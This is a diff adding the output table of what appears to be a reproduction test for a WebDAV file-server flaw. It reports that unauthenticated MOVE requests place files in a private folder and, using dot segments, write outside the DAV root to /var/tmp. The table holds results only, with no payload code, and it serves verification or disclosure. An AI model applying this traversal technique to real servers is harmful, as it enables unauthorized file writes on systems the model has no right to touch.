@@ -1,0 +1,11 @@
+  kind     check                                                                   observed  expected  verdict
+  ------------------------------------------------------------------------------------------------------------
+  control  GET /dav/fileserver.php/public/ (alive)                                 HTTP 200  HTTP 200  OK     
+  control  GET /private/ without credentials                                       HTTP 401  HTTP 401  OK     
+  control  PUT public/poc_a_98331238.txt (no credentials)                          HTTP 201  HTTP 201  OK     
+  exploit  MOVE public -> private, no dot segments                                 HTTP 201  HTTP 201  OK     
+  control  GET private/poc_a_98331238.txt without credentials (read stays closed)  HTTP 401  HTTP 401  OK     
+  control  PUT public/poc_b_98331238.txt (no credentials)                          HTTP 201  HTTP 201  OK     
+  exploit  MOVE with 5 dot segments -> /var/tmp                                    HTTP 201  HTTP 201  OK     
+  exploit  read back /var/tmp/poc_b_98331238.txt content                           present   present   OK     
+REPRO_VERDICT: PASS unauthenticated MOVE landed a file in private/ (no dot segments) and a MARKER-B file at /var/tmp, outside the DAV root, via dot segments
